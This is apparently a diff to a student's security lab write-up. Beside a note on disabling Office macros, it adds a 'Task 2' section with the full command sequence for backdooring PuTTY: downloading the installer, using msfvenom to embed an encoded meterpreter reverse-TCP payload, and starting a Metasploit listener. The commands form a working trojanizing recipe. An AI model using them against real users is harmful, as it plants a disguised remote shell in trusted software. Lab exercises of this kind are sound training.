@@ -61,3 +61,24 @@ It tells Microsoft Word to run the code automatically the moment a document is o
 The best way that I found is to set up organization wide group policies to disable all macros automatically across office applications and only allowing execution when it is strictly required
 
 ## Task 2
+
+```
+# Downloads putty
+wget http://the.earth.li/~sgtatham/putty/latest/x86/putty.exe
+
+# Creates the Payload
+msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=10.0.17.36 lport=8009 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe
+
+# Sets up listener
+msfconsole -q
+use exploit/multi/handler
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST 10.0.17.36
+set LPORT 8009
+exploit -j
+
+```
+
+More info:
+
+https://www.offsec.com/metasploit-unleashed/backdooring-exe-files/
